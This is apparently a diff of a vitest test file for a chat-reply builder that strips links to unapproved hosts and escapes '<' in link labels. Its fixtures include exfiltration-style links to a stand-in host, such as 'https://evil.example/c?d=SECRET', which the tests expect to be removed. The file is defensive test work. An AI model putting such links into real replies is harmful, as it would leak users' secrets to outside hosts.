@@ -1,7 +1,7 @@
 import { describe, expect, it } from "vitest";
 import type { Label, Principal } from "../contracts/index.js";
 import { createDecide } from "../policy/index.js";
-import { buildReply, escapeLabels, escapeOtherTokens } from "./reply.js";
+import { buildReply, escapeOtherTokens } from "./reply.js";
 
 const decide = createDecide({ linkHosts: ["github.com", "linear.app"] });
 const asker: Principal = {
@@ -34,33 +34,22 @@ describe("buildReply", () => {
     expect(removedHosts).toEqual(["evil.example"]);
   });
 
-  it("reads < and > in a link's label as text (NIC-2412)", () => {
-    for (const [title, shown] of [
-      ["NIC-12: Home > Settings > Teams", "NIC-12: Home &gt; Settings &gt; Teams"],
-      ["NIC-13: Map<string, Order> drops keys", "NIC-13: Map&lt;string, Order&gt; drops keys"],
-      ["NIC-14: p95 < 200 ms", "NIC-14: p95 &lt; 200 ms"],
-      ["NIC-15: a -> b", "NIC-15: a -&gt; b"],
-      ["Home > p95 < 200, a -> Set<T>", "Home &gt; p95 &lt; 200, a -&gt; Set&lt;T&gt;"],
-    ] as const) {
-      expect(build(escapeLabels(`- <https://linear.app/p/1|${title}> is open`)).reply.text).toBe(
-        `- <https://linear.app/p/1|${shown}> is open`,
-      );
-      expect(
-        build(escapeLabels(`- <https://evil.example/c?d=SECRET|${title}> is open`)),
-      ).toMatchObject({
-        reply: { text: `- ${shown} (link to \`evil.example\` removed) is open` },
-        removedHosts: ["evil.example"],
-      });
-    }
-  });
-
-  it("ends a link at its own > when more follow in the text", () => {
-    for (const text of [
-      "<https://linear.app/p/1|NIC-1> is > <https://linear.app/p/2|NIC-2> and a > b > c",
-      "<https://linear.app/p/1|crash if i<n> is open\n- next a -> b\n> quoted",
+  it("never shows the address of a link whose label holds a < (NIC-2412)", () => {
+    for (const label of [
+      "Map<string, Order> drops keys>",
+      "p95 < 200 ms>",
+      "Fix </div>>",
+      "Map<str",
     ]) {
-      expect(escapeLabels(text)).toBe(text);
+      for (const host of ["evil.example", "linear.app"]) {
+        const { reply } = build(`- <https://${host}/c?d=SECRET|${label}`);
+        expect(escapeOtherTokens(reply.text)).toBe(
+          `- (link to \`${host}\` removed) ${label.replaceAll("<", "&lt;")}`,
+        );
+      }
     }
+    const link = "<https://linear.app/p/1|Map&lt;string, Order&gt;>";
+    expect(escapeOtherTokens(build(link).reply.text)).toBe(link);
   });
 
   it("filters a link that removing a link nested in its label completes", () => {
@@ -114,8 +103,8 @@ describe("buildReply", () => {
     ["<\u200bhttps://evil.example/a|x>", "&lt;\u200bhttps://evil.example/a|x>"],
     ["< !channel> < @U2>", "&lt; !channel> &lt; @U2>"],
     // A label that holds a token which stays, or a stray `<`.
-    ["<https://evil.example/a|<#C3>>", "&lt;https://evil.example/a|<#C3>>"],
-    ["<https://evil.example/a|x < y>", "&lt;https://evil.example/a|x &lt; y>"],
+    ["<https://evil.example/a|<#C3>>", "(link to `evil.example` removed) <#C3>>"],
+    ["<https://evil.example/a|x < y>", "(link to `evil.example` removed) x &lt; y>"],
     [
       "<https://evil.example/a b|<https://github.com/a>>",
       "&lt;https://evil.example/a b|<https://github.com/a>>",
